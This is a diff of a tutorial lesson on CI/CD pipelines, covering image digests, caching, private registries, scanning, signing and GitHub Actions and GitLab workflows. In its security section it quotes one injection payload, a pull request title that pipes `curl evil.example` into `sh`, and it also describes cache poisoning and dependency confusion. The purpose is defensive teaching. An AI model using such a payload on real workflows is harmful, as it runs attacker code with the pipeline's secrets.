@@ -113,14 +113,18 @@ step The fingerprint still means the image of Monday. | d>o "always" green | hi 
 
 The rules that follow from it:
 
-1. **Give each image a tag with the commit,** for people: `prices:fb11e9c`. So you can find the source of what is running.
+1. **Give each image a tag with the commit,** for people: `prices:fb11e9c`. So you can find the source of what is running. If a version ends in `-dirty`, somebody has built it with changes that are in no commit.
 2. **Deploy the digest,** for machines.
 3. **What differs between the stages comes from outside:** variables, files, secrets. This is the difference between build time and run time from [lesson 1](/programming/deploying/01-from-code-to-service/).
 4. **Going back means: deploy the old digest.** Nothing is built, so it needs seconds. It also works when GitHub is down.
 
+**And a quick repair in production** (*hotfix*)? Begin a branch at the commit that **runs in production**, not at `main`, where unfinished things may lie. Build once, deploy the digest through the same pipeline. Then bring the repair back into `main`, or the next release brings the fault back.
+
 :::caution
 Programs for the browser break rule 3, because their settings are baked in during the build. [React](/programming/deploying/11-react/) and [Next.js](/programming/deploying/12-nextjs/) show the ways out.
 :::
+
+To bring an image into **another registry**, do not use `pull`, `tag`, `push`. This takes only the image for your processor, the digest changes, and the signature is lost. `skopeo copy --all` or `crane copy` copy everything unchanged.
 
 ### The order of the steps
 
@@ -134,9 +138,13 @@ Programs for the browser break rule 3, because their settings are baked in durin
 | Deploy to the test stage, smoke test | Does it start, and does it answer? | Minutes |
 | Production | Do the numbers stay good? | Minutes to hours |
 
+In a language with a compiler (Go, Rust, Java, C#), the build already finds wrong names and types. Python, PHP, Ruby and JavaScript have no such step. There, a linter, a type checker and one start of the finished image must do it.
+
+For tests in a **real browser** (Playwright), `npm ci` brings only the library. The browser comes with `npx playwright install --with-deps chromium`.
+
 A **smoke test** is the smallest possible test of the running thing: one or two requests. The name comes from electrical engineers: switch it on, and see if there is smoke.
 
-A service such as a database for the tests is started beside the job. In GitHub Actions and GitLab CI, the word is `services:`. Many Java, .NET and Node.js projects use the library **Testcontainers**, which starts containers out of the test itself. Then the runner needs access to Docker.
+A service such as a database for the tests is started beside the job. In GitHub Actions and GitLab CI, the word is `services:`. Under which name do the tests find it? In GitLab, under the name of the image (`postgres`). In GitHub, under `localhost` and the port that you have opened, if the job runs directly on the machine. Many Java, .NET and Node.js projects use the library **Testcontainers**, which starts containers out of the test itself. Then the runner needs access to Docker.
 
 ### Fast builds on an empty runner
 
@@ -168,6 +176,8 @@ If the exact key does not exist, `restore-keys` takes the newest cache whose nam
 
 Do not cache the finished folder `node_modules`. It contains machine code for one system and one version of Node.js. The downloads are safe, the result is not.
 
+**A cache can be poisoned:** a foreign pull request writes a changed file into it, and the release takes it. GitHub keeps the caches of the branches apart. In GitLab, use separate caches for protected branches. And build releases without a common cache if you want to be sure.
+
 **The cache for layers** keeps the steps of the Dockerfile. **BuildKit** is the part of Docker that does the building. `docker buildx` is its command. It can have several *builders*, each with its own cache. A normal `docker build` simply uses the first one. BuildKit can store its cache in the registry:
 
 ```bash norun
@@ -190,6 +200,8 @@ A third kind is `RUN --mount=type=cache` in the Dockerfile. It lives inside of t
 
 **Many programs in one repository** (*monorepo*): build only what has changed. In GitHub, `on: push: paths:` starts a workflow only for certain folders. The trap: a change in a shared library or in the pipeline itself touches all programs, but no single folder. So put these paths into every list, and build everything once each night. Tools such as Nx, Turborepo, Bazel and Gradle know by themselves what depends on what.
 
+**`git describe` finds nothing in the pipeline?** The runner fetches only the last commit, without tags and history. Set `fetch-depth: 0` for `actions/checkout`, or `GIT_DEPTH: 0` in GitLab. Two more surprises of the checkout: an empty folder and a file `.gitmodules` mean that a second repository is missing (`submodules: recursive`). And a file of 130 bytes that begins with `version https://git-lfs...` is only a note where the large file lies (`lfs: true`).
+
 **Before you build a cache, measure.** Loading a cache of 2 GB can need longer than the download that it saves.
 
 ### Private registries and packages
@@ -208,11 +220,11 @@ Where each language looks up the address:
 | Maven | `~/.m2/settings.xml` (`<server>`, `<mirror>`) | `401 Unauthorized`, or `Could not find artifact` |
 | Gradle | `repositories { }`, password from `~/.gradle/gradle.properties` | `Received status code 401` |
 | .NET | `nuget.config` | `NU1301` with `401` |
-| npm, pnpm | `.npmrc` | `E401`, but often `E404 Not Found` |
+| npm, pnpm | `.npmrc` | `E401`, but often `E404 Not Found`. After a move of the registry, the old address is still in the lock file |
 | Composer | `auth.json` or `COMPOSER_AUTH` | `HTTP 401`, `403` or `404` |
 | Bundler | `BUNDLE_HOST__NAME` variable | `Authentication is required` |
 
-Two traps of Maven: the `<id>` of the `<server>` in `settings.xml` must be **the same** as the `<id>` of the repository or mirror. Otherwise Maven sends no login, without a word, and you get 401. The password can come from a variable: `${env.NEXUS_PASSWORD}`. And `maven-default-http-blocker` in an error means: the address begins with `http://`. Maven refuses it, because somebody on the way could exchange the file. Use HTTPS, and do not switch the guard off.
+Three traps of Maven. A project can name repositories in its `pom.xml`, also in old versions that you want to build again. A `<mirror>` with `<mirrorOf>*</mirrorOf>` in `settings.xml` sends **all** of them to your own registry. Then: the `<id>` of the `<server>` in `settings.xml` must be **the same** as the `<id>` of the repository or mirror. Otherwise Maven sends no login, without a word, and you get 401. The password can come from a variable: `${env.NEXUS_PASSWORD}`. And `maven-default-http-blocker` in an error means: the address begins with `http://`. Maven refuses it, because somebody on the way could exchange the file. Use HTTPS, and do not switch the guard off.
 
 **A build without internet** needs more than the packages. Often forgotten: base images, `apt`, the wrapper programs `mvnw` and `gradlew`, programs that npm packages load during the installation, fonts of Next.js, the list of holes of the scanner. Build once with a blocked network, and read which address is asked for next.
 
@@ -232,14 +244,17 @@ docker build --secret id=npmrc,src=$HOME/.npmrc .
 
 **Dependency confusion** is an attack on exactly this place. Your company has a private package `bluecup-tax`. Somebody publishes a package with the same name on the public npm, with a higher version. A badly set build asks both and takes the higher one. Protection: use names with an own scope (`@bluecup/tax`), bind this scope to your registry, and keep the lock file in Git.
 
+The same in other languages: in Python, `--extra-index-url` is exactly this badly set build, because pip then treats both places as equal. Use only **one** `--index-url`, your own registry, which passes on the public packages. In Maven, send everything to your own registry, and set there that your `groupId` is never asked for outside.
+
 ### Scans, and what to do with them
 
 | Kind | Looks at | Tools |
 | --- | --- | --- |
-| Packages (SCA) | Lock files, images | Trivy, Grype, `npm audit`, `dotnet package list --vulnerable`, `composer audit`, `bundle audit` |
+| Packages (SCA) | Lock files, images | Trivy, Grype, `npm audit`, `dotnet package list --vulnerable`, `composer audit`, `bundle audit`, `pip-audit`, `cargo audit`. `govulncheck` for Go also looks if your code really calls the bad function |
 | Secrets | The Git history | Gitleaks, TruffleHog, push protection of GitHub |
 | Own code (SAST) | Dangerous patterns | CodeQL, Semgrep |
 | The Dockerfile | Bad settings | Hadolint, Trivy |
+| The files for Kubernetes | Wrong names of fields, forbidden settings | `kubeconform`, `kubectl apply --dry-run=server`, Kyverno |
 
 Every normal image has holes on the list. If each of them stops the pipeline, somebody switches the scan off within a week. A rule that people can live with:
 
@@ -248,10 +263,10 @@ Every normal image has holes on the list. If each of them stops the pipeline, so
 3. **Scan again each night** what is running. The image does not change, but the list of known holes does. An image that was clean on Monday can be on the list on Friday.
 4. **Let a bot make the updates** (Renovate, Dependabot). Its pull requests go through the same tests.
 
-An **SBOM** (*software bill of materials*) is the list of everything in an image, like the ingredients on a jar of jam. The day a hole such as "Log4Shell" is on the news, you search in the lists instead of in forty repositories. The usual formats are **CycloneDX** and **SPDX**. The list must also contain the packages of the languages, not only those of the system. OpenSSL for example hides in several places: in the system, **inside** of the program `node`, and in Python packages such as `cryptography`. Go and Java usually bring their own code for this.
+An **SBOM** (*software bill of materials*) is the list of everything in an image, like the ingredients on a jar of jam. The day a hole such as "Log4Shell" is on the news, you search in the lists instead of in forty repositories. (A finished Go program carries its own list: `go version -m NAME`. If the hole is in Go itself, a new base image does not help. Build again with a newer Go.) The usual formats are **CycloneDX** and **SPDX**. The list must also contain the packages of the languages, not only those of the system. OpenSSL for example hides in several places: in the system, **inside** of the program `node`, and in Python packages such as `cryptography`. Go and Java usually bring their own code for this.
 
 A **signature** (tool: `cosign`) proves that the image comes from your pipeline. No key must be stored for it: the job shows its identity card (OIDC, see below), gets a certificate for some minutes, and the signature is written into a public book. In the cluster, a guard such as **Kyverno** checks two things: is there a signature, and is it from **our** repository and workflow? A signature alone means little, because everybody can sign something. **Provenance** says from which commit and by which workflow it was built. 
-**Why does the same commit give another digest today?** Even with fixed versions: files carry the time of the build. `SOURCE_DATE_EPOCH` sets one fixed time. If two people get the same digest from one commit, anybody can prove that the image really comes from this source (*reproducible build*).
+**Why does the same commit give another digest today?** Even with fixed versions: files carry the time of the build. `SOURCE_DATE_EPOCH` sets one fixed time for the data about the image. For the files in the layers, the build also needs the option `rewrite-timestamp=true`: `docker buildx build --build-arg SOURCE_DATE_EPOCH=0 --output type=image,name=IMAGE,push=true,rewrite-timestamp=true .` If two people get the same digest from one commit, anybody can prove that the image really comes from this source (*reproducible build*).
 
 ### A pipeline that cannot be misused
 
@@ -286,6 +301,8 @@ step `pull_request_target` runs with your secrets. If this job fetches the code 
   `pull_request_target` is made for small tasks such as labels, and must never start code from the pull request. Since June 2026, `actions/checkout` refuses to fetch it there by default.
 - **No text from outside in a command.** `run: echo "${{ github.event.pull_request.title }}"` is dangerous, because the title is put into the script before the shell reads it. A title such as `"; curl evil.example | sh; "` is then a command. Give it as a variable with `env:`, and write `"$TITLE"`.
 - **Own runners** for public repositories are a bad idea: strangers run commands in your network.
+- **The stars in the log are no protection.** CI systems hide a secret only as the exact text. Written in base64 or cut into pieces, it is visible. If it happened: make all secrets of this job new, and delete the log.
+- **The login fails only in pull requests of Dependabot?** They get no normal secrets, like those from strangers. Do login and push only on `main`.
 
 ### Reading a workflow of GitHub Actions
 
@@ -324,8 +341,25 @@ jobs:
 | `run` | A command in the shell |
 | `needs: check` | Wait for this job, and only start if it was good |
 | `if: github.event_name == 'push'` | Only for pushes, not for pull requests |
-| `environment: production` | Own secrets, and if set, a person must approve |
-| `concurrency` | Only one at a time. The **new** run waits. With `cancel-in-progress: true`, the old one is stopped instead |
+| `environment: production` | Own secrets, and if set, a person must approve ("Required reviewers"). **Not everywhere, see below** |
+| `concurrency` | Only one at a time. The **new** run waits. Only one can wait: if a third one comes, the waiting one is cancelled (`queue: max` keeps up to 100). With `cancel-in-progress: true`, the running one is stopped instead |
+
+:::danger[In a private repository, the approval may not exist]
+GitHub offers "Required reviewers" for public repositories, and for private ones only with GitHub **Enterprise** (as of December 2026). In a private repository with Free, Pro or Team, nothing waits: the job `production` starts at once. Then take the job out of this file, and make a second workflow that a person must start:
+
+```yaml
+name: promote
+on:
+  workflow_dispatch:
+    inputs:
+      digest:
+        description: "The digest from the test stage, sha256:..."
+        required: true
+        type: string
+```
+
+`workflow_dispatch` means: it begins only when somebody presses "Run workflow" and fills in the digest. The complete file is in the lab, `start/.github/workflows/promote.yml`.
+:::
 
 The usual rights in `permissions`:
 
@@ -375,6 +409,8 @@ The second half of the same file builds the image and deploys it. You find the c
 
 **`${{ ... }}`** is a gap in the text. GitHub fills it in **before** the shell sees the line. `github.sha` is the commit, `github.repository` the name `owner/repository`, `secrets.NAME` a secret.
 
+If your name on GitHub has capital letters, write the address of the image by hand in small letters, for example `ghcr.io/bluecup/prices`. Images do not allow capital letters, and the build stops with `repository name must be lowercase`.
+
 **How does the digest get from one job into the other?** Each job has its own machine, so a file is not enough. It goes in three small steps:
 
 1. The step that builds gets a name: `id: image`. It writes down a value called `digest`.
@@ -387,6 +423,8 @@ A step of your own writes such a value with `echo "digest=sha256:..." >> "$GITHU
 
 **Several repositories, one pipeline.** Do not copy the file forty times. GitHub has *reusable workflows* (`on: workflow_call`, called with `uses: bluecup/pipelines/.github/workflows/deliver.yml@v3`), GitLab has `include:` and components, Jenkins has shared libraries. Give them versions, and try a new version with one team first.
 
+**A switch in the program** (*feature flag*) separates two things: the new code **is** in production, but the users do not see it yet. Somebody switches it on in the settings, first for a few users. Switching it off again needs seconds and no deployment.
+
 ### The same in GitLab CI, and others
 
 | GitHub Actions | GitLab CI | Jenkins |
@@ -398,7 +436,7 @@ A step of your own writes such a value with `echo "digest=sha256:..." >> "$GITHU
 | `runs-on` | `tags`, `image` | `agent` |
 | `environment` with approval | `when: manual`, protected environments | `input` |
 | `actions/cache` | `cache:` | Plugins |
-| `upload-artifact` | `artifacts:` | `archiveArtifacts` |
+| `upload-artifact` (it loses the right to execute, so `chmod +x` after it) | `artifacts:` | `archiveArtifacts` |
 
 `tags` in GitLab has nothing to do with the tags of images. It chooses the runner that has this label. `image` is the container in which the job runs.
 
@@ -443,12 +481,14 @@ deploy-production:
 | --- | --- |
 | `stages` | The order. All jobs of one stage run at the same time |
 | `$CI_...` | Variables that GitLab sets by itself: the commit, the address of the registry, a login for this job |
-| `services: [docker:29-dind]` | A second container with a Docker server, because the job itself has none |
+| `services: [docker:29-dind]` | A second container with a Docker server, because the job itself has none. The runner must allow it: `privileged = true` and the volume `/certs/client` in its settings. The runners of GitLab.com have this. An own one gets nearly all rights on its server by it, so use it only for code that you trust |
 | `rules` with `if` | Only for the main branch |
 | `dotenv: release.env` | The file has a line `RELEASE=...@sha256:...`. Later jobs get it as a variable. So the digest travels |
 | `tags: [prices]` | Our own runner on the target server, for the same reason as above |
 | `resource_group` | Only one deployment at a time |
 | `when: manual` | Waits until a person presses the button |
+
+**A variable is empty in one branch only?** In GitLab, *protected* variables exist only in jobs of protected branches and tags. For `hotfix/*`, protect this pattern too, and do not take the protection off the variable. (*Masked* means something else: hidden in the log.)
 
 (In our lab file, the lines that write `release.env` stand directly in `script`. `write-release.sh` only stands for them here.)
 
@@ -491,7 +531,7 @@ Not everything ends as an image. Android, iPhone and Windows programs are **sign
 
 1. **Measure.** The page of the last run shows the time of each step: download of the packages 4 minutes, tests 5, image 7, deployment 2, rest 1.
 2. **Packages.** There is no cache. One line, `cache: maven` in `actions/setup-java`, saves 3.5 minutes.
-3. **Image.** The Dockerfile calls Maven again, with its own download. But a jar was already built before the tests. Now a first job `package` makes the jar without tests (`mvn -B package -DskipTests`, half a minute with the cache) and stores it with `upload-artifact`. The job `image` fetches it with `download-artifact` and only copies its layers, as in [Java applications](/programming/deploying/05-java-applications/). 7 minutes become 40 seconds.
+3. **Image.** The Dockerfile calls Maven again, with its own download. But `mvn verify` has already built a jar, directly after the tests. Now a first job `package` makes the jar without tests (`mvn -B package -DskipTests`, half a minute with the cache) and stores it with `upload-artifact`. The job `image` fetches it with `download-artifact` and only copies its layers, as in [Java applications](/programming/deploying/05-java-applications/). 7 minutes become 40 seconds.
 4. **Tests.** They run in their own job **beside** the image, and not before it. So the 40 seconds disappear behind the 5 minutes of the tests. The deployment needs both jobs.
 5. **Result:** half a minute for the jar, 5 for the tests, 2 for the deployment, 1 for the rest: about 8 and a half minutes. The slowest part is now the tests, and this is the right place for the time.
 
@@ -798,7 +838,7 @@ curl -s http://localhost:8170/v2/prices/tags/list
 {"name":"prices","tags":["1d19e69","b446f48","cache","demo"]}
 ```
 
-Our program has 40 lines. The image has some hundred parts. A `purl` (*package URL*) is the address of one part: kind, name, version.
+Our program has about 30 lines. The image has some hundred parts. A `purl` (*package URL*) is the address of one part: kind, name, version.
 
 **10. Clean up** when you have done the exercises: `./teardown.sh`.
 
@@ -944,7 +984,7 @@ Select or type your answers, then check them. Aim for at least 9 of 10 before yo
 - **Building again for production.** The most frequent one.
 - **Deploying `latest`.** Nobody knows what runs, and there is no way back.
 - **`command | tee log`** without `pipefail`.
-- **`continue-on-error: true` or `|| true`** at a step that was red "only sometimes". A test that fails sometimes is a fault. Repair it or remove it.
+- **`continue-on-error: true` or `|| true`** at a step that was red "only sometimes". A test that fails sometimes is a fault. Put it on a list with a name and a date, and repair it or remove it. Starting it again until it is green hides real faults.
 - **A password as `ARG`** in the Dockerfile. It stays in the history of the image.
 - **Everything in one job.** Then the installation step of any package has the key to production.
 - **"Deployed" without a health check.** `docker run -d` and `kubectl apply` are only orders. They do not say if they were carried out.
@@ -953,7 +993,7 @@ Select or type your answers, then check them. Aim for at least 9 of 10 before yo
 
 - **Clean the shelf.** Registries grow without end. Keep the images of the last weeks and everything that runs somewhere. Never remove by age alone.
 - **Measure four numbers:** how often you deploy, how long a commit needs to production, how many deployments go wrong, how long the repair takes. They are known as the **DORA** metrics.
-- **Protect the way.** `main` is protected, changes need a review, also those in the workflow files.
+- **Protect the way.** `main` is protected, changes need a review, also those in the workflow files. Two green pull requests can still break `main` together, because each was tested without the other. A *merge queue* tests them one on top of the other.
 - **Practise going back** on a calm day.
 - **GitOps** turns the last step around: the pipeline writes the new digest into a Git repository, and a program in the cluster (Argo CD, Flux) fetches it. So the pipeline needs no key to the cluster.
 - **Have a plan for a dead pipeline.** It will break on the day when you need it. Write down how to deploy an existing digest by hand.
